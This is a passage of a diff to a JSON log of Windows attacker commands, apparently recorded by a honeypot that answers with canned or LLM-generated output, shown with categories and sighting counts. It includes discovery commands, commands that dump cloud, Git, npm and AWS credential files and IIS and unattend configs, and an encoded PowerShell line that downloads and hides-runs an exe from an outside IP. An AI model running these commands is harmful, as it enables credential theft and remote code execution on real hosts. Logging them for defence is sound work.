@@ -1292,7 +1292,7 @@
     {
       "command": "(whoami) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
       "category": "discovery",
-      "times_seen": 38,
+      "times_seen": 45,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14",
@@ -1301,7 +1301,7 @@
     {
       "command": "(wmic logicaldisk get name) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
       "category": "discovery",
-      "times_seen": 11,
+      "times_seen": 13,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14",
@@ -1371,6 +1371,24 @@
       "answered_by": "llm"
     },
     {
+      "command": "(dir /s /b /a-d \"C:\\nginx\\html\" 2\u003enul | findstr /i /v /c:\"\\sql\" /c:\"\\iso\" /c:\"\\media\" /c:\"\\backup\" /c:\"\\installer\" /c:\"\\node_modules\" /c:\"\\cache\") \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
+      "category": "discovery",
+      "times_seen": 7,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-14",
+      "last_seen": "2026-12-14",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(dir /s /b /a-d C:\\inetpub\\temp\\appPools\\*.config 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
+      "category": "discovery",
+      "times_seen": 7,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-14",
+      "last_seen": "2026-12-14",
+      "answered_by": "canned"
+    },
+    {
       "command": "(C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoP -EncodedCommand CgAkAEUAcgByAG8AcgBBAGMAdABpAG8AbgBQAHIAZQBmAGUAcgBlAG4AYwBlAD0AJwBDAG8AbgB0AGkAbgB1AGUAJwAKACQAbABvAGcAPQAnAEMAOgBcAFAAcgBvAGcAcgBhAG0ARABhAHQAYQBcAHcAXABwAGMAXwBzAHQAYQBnAGUALgBsAG8AZwAnAAoAWwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbAA9AFsATgBlAHQALgBTAGUAYwB1AHIAaQB0AHkAUAByAG8AdABvAGMAbwBsAFQAeQBwAGUAXQA6ADoAVABsAHMAMQAyAAoAWwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAHIAdgBlAHIAQwBlAHIAdABpAGYAaQBjAGEAdABlAFYAYQBsAGkAZABhAHQAaQBvAG4AQwBhAGwAbABiAGEAYwBrAD0AewAkAHQAcgB1AGUAfQAKACQAZAA9AEoAbwBpAG4ALQBQAGEAdABoACAAJABlAG4AdgA6AFAAcgBvAGcAcgBhAG0ARABhAHQAYQAgACcAdwAnAAoATgBlAHcALQBJAHQAZQBtACAALQBJAHQAZQBtAFQAeQBwAGUAIABEAGkAcgBlAGMAdABvAHIAeQAgAC0ARgBvAHIAYwBlACAAJABkACAAfAAgAE8AdQB0AC0ATgB1AGwAbAAKACQAZgA9AEoAbwBpAG4ALQBQAGEAdABoACAAJABkACAAJwB3AGwALgBlAHgAZQAnAAoAaQBmACAAKAAoAFQAZQBzAHQALQBQAGEAdABoACAAJABmACkAIAAtAGEAbgBkACAAKAAoAEcAZQB0AC0ASQB0AGUAbQAgACQAZgApAC4ATABlAG4AZwB0AGgAIAAtAGUAcQAgADIAMwAxADYAMwA5ADAANAApACkAIAB7AAoAIAAgACcARABMAC0AUwBLAEkAUAAgAGEAbAByAGUAYQBkAHkAIABwAHIAZQBzAGUAbgB0ACcACgB9ACAAZQBsAHMAZQAgAHsACgAgACAAdAByAHkAIAB7AAoAIAAgACAAIAAkAHcAYwA9AE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0AAoAIAAgACAAIAAkAHcAYwAuAEQAbwB3AG4AbABvAGEAZABGAGkAbABlACgAJwBoAHQAdABwAHMAOgAvAC8ANAA1AC4ANwA2AC4AMgAzADYALgAxADgAMwA6ADgANAA0ADMALwB1AGQAbAAuAGUAeABlACcALAAkAGYAKQAKACAAIAAgACAAJwBEAEwALQBPAEsAIAAnACAAKwAgACgARwBlAHQALQBJAHQAZQBtACAAJABmACkALgBMAGUAbgBnAHQAaAAKACAAIAB9ACAAYwBhAHQAYwBoACAAewAgACcARABMAC0ARgBBAEkATAAgACcAIAArACAAJABfAC4ARQB4AGMAZQBwAHQAaQBvAG4ALgBHAGUAdABUAHkAcABlACgAKQAuAE4AYQBtAGUAIAArACAAJwA6ACAAJwAgACsAIAAkAF8ALgBFAHgAYwBlAHAAdABpAG8AbgAuAE0AZQBzAHMAYQBnAGUAIAB9AAoAfQAKAFMAdABhAHIAdAAtAFAAcgBvAGMAZQBzAHMAIAAtAEYAaQBsAGUAUABhAHQAaAAgACQAZgAgAC0AVwBpAG4AZABvAHcAUwB0AHkAbABlACAASABpAGQAZABlAG4ACgBTAHQAYQByAHQALQBTAGwAZQBlAHAAIAAtAFMAZQBjAG8AbgBkAHMAIAA1AAoAJABwAD0ARwBlAHQALQBQAHIAbwBjAGUAcwBzACAAfAAgAFcAaABlAHIAZQAtAE8AYgBqAGUAYwB0ACAAewAgACQAXwAuAFMAdABhAHIAdABUAGkAbQBlACAALQBnAHQAIAAoAEcAZQB0AC0ARABhAHQAZQApAC4AQQBkAGQAUwBlAGMAbwBuAGQAcwAoAC0AMQA1ACkAIAAtAGEAbgBkACAAJABfAC4AUABhAHQAaAAgAC0AbABpAGsAZQAgACcAKgBQAHIAbwBnAHIAYQBtAEQAYQB0AGEAKgAnACAAfQAKACcARgBJAEwARQAgACcAIAArACAAKABHAGUAdAAtAEkAdABlAG0AIAAkAGYAKQAuAEwAZQBuAGcAdABoAAoAJwBMAE8ARwAgACcAIAArACAAKAAoAEcAZQB0AC0ASQB0AGUAbQAgACQAbABvAGcAIAAtAEUAQQAgAFMAaQBsAGUAbgB0AGwAeQBDAG8AbgB0AGkAbgB1AGUAKQAuAEwAZQBuAGcAdABoACkACgAkAGgAPQBHAGUAdAAtAFAAcgBvAGMAZQBzAHMAIABkAGwAbABoAG8AcwB0ACAALQBFAEEAIABTAGkAbABlAG4AdABsAHkAQwBvAG4AdABpAG4AdQBlACAAfAAgAFcAaABlAHIAZQAtAE8AYgBqAGUAYwB0ACAAewAgACQAXwAuAFMAdABhAHIAdABUAGkAbQBlACAALQBnAHQAIAAoAEcAZQB0AC0ARABhAHQAZQApAC4AQQBkAGQAUwBlAGMAbwBuAGQAcwAoAC0AMgAwACkAIAB9AAoAaQBmACAAKAAkAGgAKQAgAHsAIAAnAEgATwBTAFQAIABkAGwAbABoAG8AcwB0ACAAUABJAEQAPQAnACAAKwAgACQAaABbADAAXQAuAEkAZAAgAH0AIABlAGwAcwBlACAAewAgACcASABPAFMAVAAgAG4AbwBuAGUAJwAgAH0A …",
       "category": "other",
       "times_seen": 6,
@@ -1380,27 +1398,9 @@
       "answered_by": "canned"
     },
     {
-      "command": "(dir /s /b /a-d \"C:\\nginx\\html\" 2\u003enul | findstr /i /v /c:\"\\sql\" /c:\"\\iso\" /c:\"\\media\" /c:\"\\backup\" /c:\"\\installer\" /c:\"\\node_modules\" /c:\"\\cache\") \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
-      "category": "discovery",
-      "times_seen": 6,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-14",
-      "last_seen": "2026-12-14",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(dir /s /b /a-d C:\\inetpub\\temp\\appPools\\*.config 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
-      "category": "discovery",
-      "times_seen": 6,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-14",
-      "last_seen": "2026-12-14",
-      "answered_by": "canned"
-    },
-    {
       "command": "(echo KH-APPPPOOLS \u0026 dir /b C:\\inetpub\\temp\\appPools 2\u003enul \u0026 echo KH-VHOSTS \u0026 dir /ad /b \"C:\\inetpub\\vhosts\" 2\u003enul \u0026 dir /ad /b \"C:\\vhosts\" 2\u003enul \u0026 dir /ad /b \"D:\\inetpub\\vhosts\" 2\u003enul \u0026 dir /ad /b \"D:\\vhosts\" 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
       "category": "discovery",
-      "times_seen": 5,
+      "times_seen": 6,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14",
@@ -1409,7 +1409,7 @@
     {
       "command": "(for %d in (C:) do @(echo KH-DRIVE:%d \u0026 dir /ad /b %d\\ 2\u003enul \u0026 echo KH-LOOSE:%d \u0026 dir /b /a-d %d\\ 2\u003enul)) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
       "category": "discovery",
-      "times_seen": 5,
+      "times_seen": 6,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14",
@@ -1418,7 +1418,7 @@
     {
       "command": "(powershell -NoP -NonI -c \"Add-Type -A System.Web; [System.Web.HttpRuntime]::AppDomainAppPath\") \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
       "category": "discovery",
-      "times_seen": 5,
+      "times_seen": 6,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14",
@@ -1427,7 +1427,7 @@
     {
       "command": "(type \"C:\\Windows\\System32\\inetsrv\\config\\applicationHost.config\" 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
       "category": "credential access",
-      "times_seen": 5,
+      "times_seen": 6,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14",
@@ -1436,7 +1436,7 @@
     {
       "command": "(dir /s /b /a-d \"C:\\Apache24\\htdocs\\*.env\" \"C:\\Apache24\\htdocs\\.env.*\" \"C:\\Apache24\\htdocs\\web.config\" \"C:\\Apache24\\htdocs\\appsettings*.json\" \"C:\\Apache24\\htdocs\\secrets.json\" \"C:\\Apache24\\htdocs\\wp-config.php\" \"C:\\Apache24\\htdocs\\config.php\" \"C:\\Apache24\\htdocs\\configuration.php\" \"C:\\Apache24\\htdocs\\database.php\" \"C:\\Apache24\\htdocs\\settings.py\" \"C:\\Apache24\\htdocs\\docker-compose.yml\" \"C:\\Apache24\\htdocs\\docker-compose.yaml\" \"C:\\Apache24\\htdocs\\.git-credentials\" \"C:\\Apache24\\htdocs\\_netrc\" \"C:\\Apache24\\htdocs\\.npmrc\" \"C:\\Apache24\\htdocs\\.pypirc\" \"C:\\Apache24\\htdocs\\credentials\" 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
       "category": "credential access",
-      "times_seen": 4,
+      "times_seen": 5,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14",
@@ -1445,7 +1445,7 @@
     {
       "command": "(dir /s /b /a-d \"C:\\inetpub\\wwwroot\\*.env\" \"C:\\inetpub\\wwwroot\\.env.*\" \"C:\\inetpub\\wwwroot\\web.config\" \"C:\\inetpub\\wwwroot\\appsettings*.json\" \"C:\\inetpub\\wwwroot\\secrets.json\" \"C:\\inetpub\\wwwroot\\wp-config.php\" \"C:\\inetpub\\wwwroot\\config.php\" \"C:\\inetpub\\wwwroot\\configuration.php\" \"C:\\inetpub\\wwwroot\\database.php\" \"C:\\inetpub\\wwwroot\\settings.py\" \"C:\\inetpub\\wwwroot\\docker-compose.yml\" \"C:\\inetpub\\wwwroot\\docker-compose.yaml\" \"C:\\inetpub\\wwwroot\\.git-credentials\" \"C:\\inetpub\\wwwroot\\_netrc\" \"C:\\inetpub\\wwwroot\\.npmrc\" \"C:\\inetpub\\wwwroot\\.pypirc\" \"C:\\inetpub\\wwwroot\\credentials\" 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
       "category": "credential access",
-      "times_seen": 4,
+      "times_seen": 5,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14",
@@ -1454,7 +1454,7 @@
     {
       "command": "(dir /s /b /a-d \"C:\\wamp64\\www\\*.env\" \"C:\\wamp64\\www\\.env.*\" \"C:\\wamp64\\www\\web.config\" \"C:\\wamp64\\www\\appsettings*.json\" \"C:\\wamp64\\www\\secrets.json\" \"C:\\wamp64\\www\\wp-config.php\" \"C:\\wamp64\\www\\config.php\" \"C:\\wamp64\\www\\configuration.php\" \"C:\\wamp64\\www\\database.php\" \"C:\\wamp64\\www\\settings.py\" \"C:\\wamp64\\www\\docker-compose.yml\" \"C:\\wamp64\\www\\docker-compose.yaml\" \"C:\\wamp64\\www\\.git-credentials\" \"C:\\wamp64\\www\\_netrc\" \"C:\\wamp64\\www\\.npmrc\" \"C:\\wamp64\\www\\.pypirc\" \"C:\\wamp64\\www\\credentials\" 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
       "category": "credential access",
-      "times_seen": 4,
+      "times_seen": 5,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14",
@@ -1463,7 +1463,7 @@
     {
       "command": "(dir /s /b /a-d \"C:\\wamp\\www\\*.env\" \"C:\\wamp\\www\\.env.*\" \"C:\\wamp\\www\\web.config\" \"C:\\wamp\\www\\appsettings*.json\" \"C:\\wamp\\www\\secrets.json\" \"C:\\wamp\\www\\wp-config.php\" \"C:\\wamp\\www\\config.php\" \"C:\\wamp\\www\\configuration.php\" \"C:\\wamp\\www\\database.php\" \"C:\\wamp\\www\\settings.py\" \"C:\\wamp\\www\\docker-compose.yml\" \"C:\\wamp\\www\\docker-compose.yaml\" \"C:\\wamp\\www\\.git-credentials\" \"C:\\wamp\\www\\_netrc\" \"C:\\wamp\\www\\.npmrc\" \"C:\\wamp\\www\\.pypirc\" \"C:\\wamp\\www\\credentials\" 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
       "category": "credential access",
-      "times_seen": 4,
+      "times_seen": 5,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14",
@@ -1472,7 +1472,7 @@
     {
       "command": "(dir /s /b /a-d \"C:\\xampp\\htdocs\\*.env\" \"C:\\xampp\\htdocs\\.env.*\" \"C:\\xampp\\htdocs\\web.config\" \"C:\\xampp\\htdocs\\appsettings*.json\" \"C:\\xampp\\htdocs\\secrets.json\" \"C:\\xampp\\htdocs\\wp-config.php\" \"C:\\xampp\\htdocs\\config.php\" \"C:\\xampp\\htdocs\\configuration.php\" \"C:\\xampp\\htdocs\\database.php\" \"C:\\xampp\\htdocs\\settings.py\" \"C:\\xampp\\htdocs\\docker-compose.yml\" \"C:\\xampp\\htdocs\\docker-compose.yaml\" \"C:\\xampp\\htdocs\\.git-credentials\" \"C:\\xampp\\htdocs\\_netrc\" \"C:\\xampp\\htdocs\\.npmrc\" \"C:\\xampp\\htdocs\\.pypirc\" \"C:\\xampp\\htdocs\\credentials\" 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
       "category": "credential access",
-      "times_seen": 4,
+      "times_seen": 5,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14",
@@ -1481,7 +1481,7 @@
     {
       "command": "(set \u0026 echo KH-REG-HKLM \u0026 reg query \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Session Manager\\Environment\" 2\u003enul \u0026 echo KH-REG-HKCU \u0026 reg query \"HKCU\\Environment\" 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
       "category": "discovery",
-      "times_seen": 4,
+      "times_seen": 5,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14",
@@ -1494,6 +1494,33 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-13",
       "last_seen": "2026-12-13",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(echo ===FILE:C:\\Users\\*\\.azure\\accessTokens.json=== \u0026 type \"C:\\Users\\*\\.azure\\accessTokens.json\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\.azure\\azureProfile.json=== \u0026 type \"C:\\Users\\*\\.azure\\azureProfile.json\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\.config\\gcloud\\application_default_credentials.json=== \u0026 type \"C:\\Users\\*\\.config\\gcloud\\application_default_credentials.json\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\.kube\\config=== \u0026 type \"C:\\Users\\*\\.kube\\config\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\.git-credentials=== \u0026 type \"C:\\Users\\*\\.git-credentials\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\_netrc=== \u0026 type \"C:\\Users\\*\\_netrc\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\.npmrc=== \u0026 type \"C:\\Users\\*\\.npmrc\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\.pypirc=== \u0026 type \"C:\\Users\\*\\.pypirc\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\System32\\config\\systemprofile\\.aws\\credentials=== \u0026 type \"C:\\Windows\\System32\\config\\systemprofile\\.aws\\credentials\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\System32\\config\\systemprofile\\.aws\\config=== \u0026 type \"C:\\Windows\\System32\\config\\systemprofile\\.aws\\config\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\System32\\config\\systemprofile\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt=== \u0026 type \"C:\\Windows\\System32\\config\\systemprofile\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\SysWOW64\\config\\systemprofile\\.aws\\credentials=== \u0026 type \"C:\\Windows\\SysWOW64\\config\\systemprofile\\.aws\\credentials\" 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
+      "category": "credential access",
+      "times_seen": 3,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-14",
+      "last_seen": "2026-12-14",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(echo ===FILE:C:\\Windows\\ServiceProfiles\\*\\.aws\\credentials=== \u0026 type \"C:\\Windows\\ServiceProfiles\\*\\.aws\\credentials\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\ServiceProfiles\\*\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt=== \u0026 type \"C:\\Windows\\ServiceProfiles\\*\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt\" 2\u003enul \u0026 echo ===FILE:C:\\Program Files ^(x86^)\\Plesk\\admin\\conf\\php.ini=== \u0026 type \"C:\\Program Files (x86)\\Plesk\\admin\\conf\\php.ini\" 2\u003enul \u0026 echo ===FILE:C:\\ProgramData\\Docker\\config.json=== \u0026 type \"C:\\ProgramData\\Docker\\config.json\" 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
+      "category": "credential access",
+      "times_seen": 3,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-14",
+      "last_seen": "2026-12-14",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(echo ===FILE:C:\\inetpub\\wwwroot\\web.config=== \u0026 type \"C:\\inetpub\\wwwroot\\web.config\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\System32\\inetsrv\\config\\applicationHost.config=== \u0026 type \"C:\\Windows\\System32\\inetsrv\\config\\applicationHost.config\" 2\u003enul \u0026 echo ===FILE:C:\\inetpub\\history\\*\\applicationHost.config=== \u0026 type \"C:\\inetpub\\history\\*\\applicationHost.config\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\Panther\\Unattend.xml=== \u0026 type \"C:\\Windows\\Panther\\Unattend.xml\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\Panther\\Unattended.xml=== \u0026 type \"C:\\Windows\\Panther\\Unattended.xml\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\System32\\sysprep\\unattend.xml=== \u0026 type \"C:\\Windows\\System32\\sysprep\\unattend.xml\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\System32\\sysprep\\sysprep.xml=== \u0026 type \"C:\\Windows\\System32\\sysprep\\sysprep.xml\" 2\u003enul \u0026 echo ===FILE:C:\\unattend.xml=== \u0026 type \"C:\\unattend.xml\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\.aws\\credentials=== \u0026 type \"C:\\Users\\*\\.aws\\credentials\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\.aws\\config=== \u0026 type \"C:\\Users\\*\\.aws\\config\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt=== \u0026 type \"C:\\Users\\*\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\.docker\\config.json=== \u0026 type \"C:\\Users\\*\\.docker\\config.json\" 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
+      "category": "credential access",
+      "times_seen": 3,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-14",
+      "last_seen": "2026-12-14",
       "answered_by": "canned"
     },
     {
@@ -1551,25 +1578,7 @@
       "answered_by": "canned"
     },
     {
-      "command": "(echo ===FILE:C:\\Users\\*\\.azure\\accessTokens.json=== \u0026 type \"C:\\Users\\*\\.azure\\accessTokens.json\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\.azure\\azureProfile.json=== \u0026 type \"C:\\Users\\*\\.azure\\azureProfile.json\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\.config\\gcloud\\application_default_credentials.json=== \u0026 type \"C:\\Users\\*\\.config\\gcloud\\application_default_credentials.json\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\.kube\\config=== \u0026 type \"C:\\Users\\*\\.kube\\config\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\.git-credentials=== \u0026 type \"C:\\Users\\*\\.git-credentials\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\_netrc=== \u0026 type \"C:\\Users\\*\\_netrc\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\.npmrc=== \u0026 type \"C:\\Users\\*\\.npmrc\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\.pypirc=== \u0026 type \"C:\\Users\\*\\.pypirc\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\System32\\config\\systemprofile\\.aws\\credentials=== \u0026 type \"C:\\Windows\\System32\\config\\systemprofile\\.aws\\credentials\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\System32\\config\\systemprofile\\.aws\\config=== \u0026 type \"C:\\Windows\\System32\\config\\systemprofile\\.aws\\config\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\System32\\config\\systemprofile\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt=== \u0026 type \"C:\\Windows\\System32\\config\\systemprofile\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\SysWOW64\\config\\systemprofile\\.aws\\credentials=== \u0026 type \"C:\\Windows\\SysWOW64\\config\\systemprofile\\.aws\\credentials\" 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
-      "category": "credential access",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-14",
-      "last_seen": "2026-12-14",
-      "answered_by": "canned"
-    },
-    {
       "command": "(echo ===FILE:C:\\Users\\*\\.azure\\azureProfile.json=== \u0026 type \"C:\\Users\\*\\.azure\\azureProfile.json\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\.config\\gcloud\\application_default_credentials.json=== \u0026 type \"C:\\Users\\*\\.config\\gcloud\\application_default_credentials.json\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\.kube\\config=== \u0026 type \"C:\\Users\\*\\.kube\\config\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\.git-credentials=== \u0026 type \"C:\\Users\\*\\.git-credentials\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\_netrc=== \u0026 type \"C:\\Users\\*\\_netrc\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\.npmrc=== \u0026 type \"C:\\Users\\*\\.npmrc\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\.pypirc=== \u0026 type \"C:\\Users\\*\\.pypirc\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\System32\\config\\systemprofile\\.aws\\credentials=== \u0026 type \"C:\\Windows\\System32\\config\\systemprofile\\.aws\\credentials\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\System32\\config\\systemprofile\\.aws\\config=== \u0026 type \"C:\\Windows\\System32\\config\\systemprofile\\.aws\\config\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\System32\\config\\systemprofile\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt=== \u0026 type \"C:\\Windows\\System32\\config\\systemprofile\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\SysWOW64\\config\\systemprofile\\.aws\\credentials=== \u0026 type \"C:\\Windows\\SysWOW64\\config\\systemprofile\\.aws\\credentials\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\ServiceProfiles\\*\\.aws\\credentials=== \u0026 type \"C:\\Windows\\ServiceProfiles\\*\\.aws\\credentials\" 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
-      "category": "credential access",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-14",
-      "last_seen": "2026-12-14",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(echo ===FILE:C:\\Windows\\ServiceProfiles\\*\\.aws\\credentials=== \u0026 type \"C:\\Windows\\ServiceProfiles\\*\\.aws\\credentials\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\ServiceProfiles\\*\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt=== \u0026 type \"C:\\Windows\\ServiceProfiles\\*\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt\" 2\u003enul \u0026 echo ===FILE:C:\\Program Files ^(x86^)\\Plesk\\admin\\conf\\php.ini=== \u0026 type \"C:\\Program Files (x86)\\Plesk\\admin\\conf\\php.ini\" 2\u003enul \u0026 echo ===FILE:C:\\ProgramData\\Docker\\config.json=== \u0026 type \"C:\\ProgramData\\Docker\\config.json\" 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 